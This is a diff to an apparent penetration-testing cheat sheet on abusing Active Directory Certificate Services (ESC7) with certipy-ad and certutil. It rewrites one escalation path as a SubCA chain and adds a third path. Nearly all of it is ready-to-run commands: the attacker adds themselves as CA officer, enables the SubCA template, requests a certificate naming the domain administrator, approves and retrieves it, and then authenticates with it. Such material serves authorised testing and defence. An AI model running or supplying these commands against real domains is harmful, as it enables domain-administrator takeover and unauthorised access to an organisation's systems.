@@ -2467,7 +2467,7 @@ certipy-ad ca -ca '<CA_NAME>' -add-officer '<USER>' -u '<USER>@<DOMAIN>' -p '<PA
 
 # 2. Enable EDITF_ATTRIBUTESUBJECTALTNAME2 — Certipy 5 cannot set CA flags, so run this from Windows as the ManageCA user
 certutil -config "<CA_HOST>\<CA_NAME>" -setreg policy\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2
-# Only takes effect after CertSvc restarts, which needs admin on the CA. No restart → use attack path 2.
+# Only takes effect after CertSvc restarts, which needs admin on the CA. No restart → use the SubCA chain in attack path 2 below.
 
 # 3. Now exploit as ESC1/ESC6 — request cert with arbitrary UPN
 certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'User' -upn 'administrator@<DOMAIN>' -target <DC_IP>
@@ -2475,16 +2475,29 @@ certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'U
 # 4. Authenticate with the certificate
 certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP> -domain <DOMAIN>
 
-# Attack path 2: ManageCertificates → approve pending requests
-# If a template requires CA manager approval (pending state):
-# 1. Request a certificate (it goes to pending)
-certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<TEMPLATE>' -upn 'administrator@<DOMAIN>' -target <DC_IP>
-# Note the request ID from output
+# Attack path 2: ManageCA + ManageCertificates → SubCA (works with no CA restart; this is the ESC7 path that always works)
+# 1. Add yourself as CA officer so you also hold ManageCertificates
+certipy-ad ca -ca '<CA_NAME>' -add-officer '<USER>' -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 2. Approve the pending request (requires ManageCertificates)
+# 2. Enable the built-in SubCA template on the CA (ManageCA)
+certipy-ad ca -ca '<CA_NAME>' -enable-template SubCA -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
+
+# 3. Request a certificate as domain admin — denied because SubCA needs CA Admin approval; note the request ID
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'SubCA' -upn 'administrator@<DOMAIN>' -target <DC_IP>
+
+# 4. Approve the pending request (ManageCertificates)
 certipy-ad ca -ca '<CA_NAME>' -issue-request <REQUEST_ID> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 3. Retrieve the issued certificate
+# 5. Retrieve the now-issued certificate
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -retrieve <REQUEST_ID> -target <DC_IP>
+
+# 6. Authenticate with the certificate
+certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP> -domain <DOMAIN>
+
+# Attack path 3: ManageCertificates alone → approve a pending request on a template that already needs manager approval
+# Only works when such a template exists and someone (you or a victim) already has or can file a request against it.
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<APPROVAL_TEMPLATE>' -upn 'administrator@<DOMAIN>' -target <DC_IP>
+certipy-ad ca  -ca '<CA_NAME>' -issue-request <REQUEST_ID> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -retrieve <REQUEST_ID> -target <DC_IP>
 ```
 
